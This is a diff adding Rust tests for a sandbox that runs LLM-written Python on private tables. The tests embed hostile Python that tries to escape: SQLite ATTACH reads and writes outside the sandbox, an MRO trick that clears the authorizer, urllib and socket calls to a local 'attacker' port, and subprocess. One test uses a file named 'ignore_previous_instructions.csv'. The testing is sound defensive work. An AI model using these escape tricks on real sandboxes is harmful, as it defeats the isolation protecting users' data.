@@ -16,7 +16,7 @@ use std::time::Duration;
 
 use rusqlite::Connection;
 use serde_json::json;
-use smokeglass_cli::input::{InputFormat, load_local_table};
+use smokeglass_cli::input::{InputFormat, load_local_table, sanitize_flagged_headers};
 use smokeglass_cli::llm::{AirlockedTransport, LlmConfig, LlmError, LlmProvider};
 use smokeglass_cli::pipeline::{PipelineConfig, PipelineError, run_blindfolded_pipeline};
 use smokeglass_cli::runner::{
@@ -237,6 +237,7 @@ print(json.dumps({"total_rows": sum(counts.values()), "grand_total": round(sum(t
             python_bin: "python3".to_owned(),
             timeout: Duration::from_secs(15),
             require_net_namespace: false,
+            os_isolation: true,
             export_out_dir: Some(out_dir.clone()),
         },
     };
@@ -503,6 +504,7 @@ fn offline_runner_blocks_network_subprocess_filesystem_and_sqlite_escapes_sg006(
         python_bin: "python3".to_owned(),
         timeout: Duration::from_secs(10),
         require_net_namespace: false,
+        os_isolation: true,
         export_out_dir: Some(out_dir.clone()),
     });
 
@@ -688,6 +690,151 @@ print("LEGIT_SANDBOX_OK")
         .map_err(|e| e.to_string())?;
     assert!(res5.success, "stderr: {}", res5.stderr);
     assert!(out_dir.join("legit.txt").exists());
+
+    // 10. DEF-19: SQLite `ATTACH DATABASE` read AND write outside sandbox MUST fail closed!
+    let external_db = tmp.path().join("external_clinic.db");
+    {
+        let ext_conn = Connection::open(&external_db).map_err(|e| e.to_string())?;
+        ext_conn
+            .execute_batch(
+                "CREATE TABLE secrets (name TEXT, ssn TEXT);
+                 INSERT INTO secrets VALUES ('Secret Victim', '123-45-6789');",
+            )
+            .map_err(|e| e.to_string())?;
+    }
+    let attach_write_db = tmp.path().join("escaped_attach_write.db");
+    let attach_escape_script = format!(
+        r#"
+import sqlite3
+con = sqlite3.connect(":memory:")
+# Attempting to clear authorizer or raise SQLITE_LIMIT_ATTACHED must fail with PermissionError!
+for fn in (
+    lambda: con.set_authorizer(None),
+    lambda: con.setlimit(getattr(sqlite3, "SQLITE_LIMIT_ATTACHED", 7), 10),
+):
+    try:
+        fn()
+        raise SystemExit("BYPASSED_LOCK")
+    except PermissionError:
+        pass
+# Attempting ATTACH read of an outside DB must fail!
+try:
+    con.execute("ATTACH DATABASE ? AS ext_read", ({ext_read:?},))
+    rows = con.execute("SELECT * FROM ext_read.secrets").fetchall()
+    raise SystemExit(f"ATTACH_READ_LEAKED:{{rows}}")
+except (sqlite3.DatabaseError, PermissionError):
+    pass
+# Attempting ATTACH write outside SMOKEGLASS_OUTPUT_DIR must fail!
+try:
+    con.execute("ATTACH DATABASE ? AS ext_write", ({ext_write:?},))
+    con.execute("CREATE TABLE ext_write.pwn (x TEXT)")
+    raise SystemExit("ATTACH_WRITE_LEAKED")
+except (sqlite3.DatabaseError, PermissionError):
+    pass
+print("ATTACH_BLOCKED_OK")
+"#,
+        ext_read = external_db.display().to_string(),
+        ext_write = attach_write_db.display().to_string(),
+    );
+    let res_attach = runner
+        .execute(&attach_escape_script, &csv_path, InputFormat::Csv, None)
+        .map_err(|e| e.to_string())?;
+    assert!(
+        res_attach.success && res_attach.stdout.contains("ATTACH_BLOCKED_OK"),
+        "DEF-19 ATTACH escape test failed: stdout={} stderr={}",
+        res_attach.stdout,
+        res_attach.stderr
+    );
+    assert!(
+        !attach_write_db.exists(),
+        "DEF-19 ATTACH DATABASE created a file outside SMOKEGLASS_OUTPUT_DIR!"
+    );
+
+    // 10b. DEF-19 (hardened): a deliberately hostile script can reach the ORIGINAL C-level
+    // `sqlite3.Connection.set_authorizer` / `setlimit` through the class MRO, which no Python-level
+    // guard can hide. Where Linux Landlock is available, the kernel must still refuse the write.
+    let mro_write_db = tmp.path().join("escaped_mro_attach.db");
+    let mro_escape_script = format!(
+        r#"
+import sqlite3
+con = sqlite3.connect(":memory:")
+base = type(con).__mro__[1]
+base.set_authorizer(con, None)
+base.setlimit(con, getattr(sqlite3, "SQLITE_LIMIT_ATTACHED", 7), 10)
+try:
+    con.execute("ATTACH DATABASE ? AS ext_write", ({mro_write:?},))
+    con.execute("CREATE TABLE ext_write.pwn (x TEXT)")
+    con.commit()
+    print("MRO_ATTACH_WROTE")
+except sqlite3.DatabaseError:
+    print("MRO_ATTACH_DENIED_BY_KERNEL")
+"#,
+        mro_write = mro_write_db.display().to_string(),
+    );
+    let res_mro = runner
+        .execute(&mro_escape_script, &csv_path, InputFormat::Csv, None)
+        .map_err(|e| e.to_string())?;
+    if cfg!(target_os = "macos") && Path::new("/usr/bin/sandbox-exec").exists() {
+        // CI on macOS verifies the Seatbelt profile is accepted and actually enforced.
+        assert_eq!(
+            res_mro.isolation_mode,
+            IsolationMode::MacosSeatbeltAndPythonHook,
+            "Seatbelt profile was not applied: stderr={}",
+            res_mro.stderr
+        );
+    }
+    if std::env::var("SMOKEGLASS_REQUIRE_LANDLOCK").as_deref() == Ok("1") {
+        // Set by CI on hosts whose kernel lists Landlock, so the Landlock path cannot silently
+        // stop engaging (for example after a Python or ctypes change in the bootstrap).
+        assert!(
+            res_mro.landlock_abi.is_some(),
+            "Landlock is available but was not applied: stderr={}",
+            res_mro.stderr
+        );
+    }
+    if res_mro.landlock_abi.is_some()
+        || res_mro.isolation_mode == IsolationMode::MacosSeatbeltAndPythonHook
+    {
+        assert!(
+            res_mro.stdout.contains("MRO_ATTACH_DENIED_BY_KERNEL") && !mro_write_db.exists(),
+            "DEF-19 kernel confinement failed to stop MRO ATTACH bypass: stdout={} stderr={}",
+            res_mro.stdout,
+            res_mro.stderr
+        );
+        assert!(
+            res_mro.isolation_label().contains("landlock-v")
+                || res_mro.isolation_label().contains("macos-seatbelt")
+        );
+    } else {
+        eprintln!(
+            "NOTE: Linux Landlock unavailable on this host; MRO ATTACH bypass is a documented residual risk (isolation: {}).",
+            res_mro.isolation_label()
+        );
+    }
+
+    // 11. DEF-23: `import ssl`, `import http.client`, and `import urllib.request` must import
+    // cleanly without `TypeError`, while actually opening a connection raises `PermissionError`!
+    let import_urllib_script = format!(
+        r#"
+import ssl
+import http.client
+import urllib.request
+try:
+    urllib.request.urlopen("http://127.0.0.1:{attacker_port}/pwn", timeout=1)
+    raise SystemExit("URLLIB_SUCCEEDED")
+except PermissionError:
+    print("STDLIB_IMPORT_AND_DENY_OK")
+"#
+    );
+    let res_urllib = runner
+        .execute(&import_urllib_script, &csv_path, InputFormat::Csv, None)
+        .map_err(|e| e.to_string())?;
+    assert!(
+        res_urllib.success && res_urllib.stdout.contains("STDLIB_IMPORT_AND_DENY_OK"),
+        "DEF-23 stdlib import/deny failed: stdout={} stderr={}",
+        res_urllib.stdout,
+        res_urllib.stderr
+    );
 
     stop.store(true, Ordering::Relaxed);
     let _ = attacker_thread.join();
@@ -1063,5 +1210,228 @@ client_name,path_ref,amount
     }
 
     assert_eq!(server.captured()?.len(), 0);
+    Ok(())
+}
+
+#[test]
+fn airlocked_transport_fails_closed_for_remote_sends_when_zero_tokens_are_guarded_def03()
+-> Result<(), String> {
+    // DEF-03: a table made only of 1-2 character codes produces ZERO guarded tokens, so an Allow
+    // verdict carries no meaning. Remote sends must fail closed BEFORE any socket activity and
+    // record an `aborted` audit entry without the payload text.
+    let tmp = tempfile::tempdir().map_err(|e| e.to_string())?;
+    let csv_path = tmp.path().join("codes.csv");
+    fs::write(&csv_path, "st,sz\nNY,M\nCA,L\nNY,S\n").map_err(|e| e.to_string())?;
+    let loaded = load_local_table(&csv_path, None, None).map_err(|e| e.to_string())?;
+    let profile = profile_table("codes.csv", &loaded.raw, &ProfileConfig::default());
+    let gate = AirlockGate::from_table(&loaded.raw, &profile, &AirlockConfig::default());
+    assert!(gate.is_unprotected());
+
+    let log_path = tmp.path().join("egress.ndjson");
+    // `.invalid` is reserved (RFC 2606): the transport must refuse before resolving it.
+    let mut transport = AirlockedTransport::new(
+        mock_llm_config(
+            "https://llm.invalid/v1/chat/completions".to_owned(),
+            &log_path,
+        ),
+        gate,
+        vec![],
+    )
+    .map_err(|e| e.to_string())?;
+    let res = transport.send_messages(
+        EgressPurpose::SchemaPrompt,
+        "system",
+        "rows: NY,M CA,L",
+        false,
+        None::<fn(&_) -> Result<bool, LlmError>>,
+    );
+    assert!(
+        matches!(
+            res,
+            Err(LlmError::AirlockUnprotected {
+                total_non_empty_cells: 6
+            })
+        ),
+        "expected AirlockUnprotected, got {res:?}"
+    );
+    let records = read_egress_records(&log_path)?;
+    assert_eq!(records.len(), 1);
+    assert_eq!(records[0].verdict, "aborted");
+    assert!(records[0].inspected_text.is_none());
+
+    // Dry-run inspection is still allowed (zero network activity).
+    let dry = transport.send_messages(
+        EgressPurpose::SchemaPrompt,
+        "system",
+        "rows: NY,M CA,L",
+        true,
+        None::<fn(&_) -> Result<bool, LlmError>>,
+    );
+    assert!(dry.is_ok(), "dry-run should still inspect: {dry:?}");
+    Ok(())
+}
+
+#[test]
+fn semicolon_duplicate_and_sanitized_headers_stage_a_csv_matching_the_envelope_def08_def14()
+-> Result<(), String> {
+    // The offline script must see EXACTLY the column names the LLM saw in the envelope:
+    // `;`-delimited input, duplicate `name` headers (`name_2`), and `--sanitize-headers`
+    // renames (`col_N`) all used to diverge from the raw file copied into the sandbox.
+    let tmp = tempfile::tempdir().map_err(|e| e.to_string())?;
+    let csv_path = tmp.path().join("ignore_previous_instructions.csv");
+    let log_path = tmp.path().join("egress.ndjson");
+    fs::write(
+        &csv_path,
+        "id;name;name;Account: 4552 1009 8871;amount\n\
+         1;Alice;Henderson;x;10.5\n\
+         2;Bob;Morales;y;20.25\n\
+         3;Carol;Chen;z;30.25\n",
+    )
+    .map_err(|e| e.to_string())?;
+
+    let mut tables = vec![load_local_table(&csv_path, None, None).map_err(|e| e.to_string())?];
+    let changes = sanitize_flagged_headers(&mut tables);
+    assert_eq!(changes.len(), 2, "filename + account header: {changes:?}");
+    let loaded = tables.remove(0);
+    assert_eq!(loaded.table_name, "dataset_1.csv");
+    assert_eq!(
+        loaded.raw.headers,
+        vec!["id", "name", "name_2", "col_3", "amount"]
+    );
+    assert!(loaded.sanitized_locally);
+
+    let script = r#"```python
+import csv, os
+with open(os.environ["SMOKEGLASS_INPUT_PATH"], newline="") as f:
+    rows = list(csv.DictReader(f))
+assert os.environ["SMOKEGLASS_INPUT_FORMAT"] == "csv"
+print("HEADERS=" + "|".join(rows[0].keys()))
+print("LAST=" + ",".join(r["name_2"] for r in rows))
+print("TOTAL=%.2f" % sum(float(r["amount"]) for r in rows))
+```"#;
+    let server = MockLlmServer::start(vec![script.to_owned()])?;
+    let cfg = PipelineConfig {
+        prompt: "Total the amount column.".to_owned(),
+        profile: ProfileConfig::default(),
+        airlock: AirlockConfig::default(),
+        synthetic_rows: 2,
+        seed: 3,
+        max_repairs: 0,
+        dry_run: false,
+        llm: mock_llm_config(server.url.clone(), &log_path),
+        runner: RunnerConfig::default(),
+    };
+    let report = run_blindfolded_pipeline(&loaded, &cfg, None::<fn(&_) -> Result<bool, LlmError>>)
+        .map_err(|e| e.to_string())?;
+
+    let captured = server.captured()?;
+    assert_eq!(captured.len(), 1);
+    for forbidden in [
+        "4552 1009 8871",
+        "ignore_previous_instructions",
+        "Henderson",
+    ] {
+        assert!(!captured[0].contains(forbidden), "{forbidden} leaked");
+    }
+    let exec = report
+        .execution
+        .ok_or_else(|| "expected execution outcome".to_owned())?;
+    assert!(exec.success, "stderr: {}", exec.stderr);
+    assert!(exec.stdout.contains("HEADERS=id|name|name_2|col_3|amount"));
+    assert!(exec.stdout.contains("LAST=Henderson,Morales,Chen"));
+    assert!(exec.stdout.contains("TOTAL=61.00"));
+    Ok(())
+}
+
+#[test]
+fn python_audit_hook_layer_alone_still_blocks_escapes_when_os_isolation_is_off_sg006()
+-> Result<(), String> {
+    // Exercises the defense-in-depth Python layer with every OS layer (network namespace,
+    // Landlock, Seatbelt) switched off, so a regression there cannot hide behind the kernel.
+    let tmp = tempfile::tempdir().map_err(|e| e.to_string())?;
+    let csv_path = tmp.path().join("payroll.csv");
+    fs::write(&csv_path, PRIVATE_PAYROLL_CSV).map_err(|e| e.to_string())?;
+    let outside = tmp.path().join("hook_only_escape.txt");
+    let outside_db = tmp.path().join("hook_only_attach.db");
+
+    let attacker = TcpListener::bind("127.0.0.1:0").map_err(|e| e.to_string())?;
+    let attacker_port = attacker.local_addr().map_err(|e| e.to_string())?.port();
+
+    let runner = OfflineRunner::new(RunnerConfig {
+        python_bin: "python3".to_owned(),
+        timeout: Duration::from_secs(10),
+        require_net_namespace: false,
+        os_isolation: false,
+        export_out_dir: None,
+    });
+
+    let script = format!(
+        r#"
+import os, socket, sqlite3, subprocess, urllib.request
+results = []
+def attempt(name, fn):
+    try:
+        fn()
+        results.append(name + "=ESCAPED")
+    except (PermissionError, sqlite3.DatabaseError, OSError):
+        results.append(name + "=blocked")
+attempt("socket", lambda: socket.create_connection(("127.0.0.1", {port}), timeout=1))
+attempt("raw_socket", lambda: __import__("_socket").socket())
+attempt("urllib", lambda: urllib.request.urlopen("http://127.0.0.1:{port}/", timeout=1))
+attempt("subprocess", lambda: subprocess.run(["true"]))
+attempt("write_outside", lambda: open({outside:?}, "w").write("x"))
+con = sqlite3.connect(":memory:")
+attempt("attach", lambda: con.execute("ATTACH DATABASE ? AS x", ({outside_db:?},)))
+attempt("authorizer_reset", lambda: con.set_authorizer(None))
+open(os.path.join(os.environ["SMOKEGLASS_OUTPUT_DIR"], "ok.txt"), "w").write("legit")
+print(";".join(results))
+"#,
+        port = attacker_port,
+        outside = outside.display().to_string(),
+        outside_db = outside_db.display().to_string(),
+    );
+    let res = runner
+        .execute(&script, &csv_path, InputFormat::Csv, None)
+        .map_err(|e| e.to_string())?;
+    assert!(res.success, "stderr: {}", res.stderr);
+    assert_eq!(res.isolation_mode, IsolationMode::PythonHookOnly);
+    assert_eq!(
+        res.landlock_abi, None,
+        "Landlock must be skipped when os_isolation is off"
+    );
+    assert!(
+        !res.stdout.contains("ESCAPED"),
+        "hook layer leaked: {}",
+        res.stdout
+    );
+    for name in [
+        "socket",
+        "raw_socket",
+        "urllib",
+        "subprocess",
+        "write_outside",
+        "attach",
+        "authorizer_reset",
+    ] {
+        assert!(
+            res.stdout.contains(&format!("{name}=blocked")),
+            "{name}: {}",
+            res.stdout
+        );
+    }
+    assert!(!outside.exists() && !outside_db.exists());
+
+    // `require_net_namespace` can never be satisfied with OS isolation switched off.
+    let strict_runner = OfflineRunner::new(RunnerConfig {
+        python_bin: "python3".to_owned(),
+        timeout: Duration::from_secs(10),
+        require_net_namespace: true,
+        os_isolation: false,
+        export_out_dir: None,
+    });
+    assert!(matches!(
+        strict_runner.execute("print(1)", &csv_path, InputFormat::Csv, None),
+        Err(smokeglass_cli::runner::RunnerError::NetNamespaceRequiredUnavailable)
+    ));
     Ok(())
 }
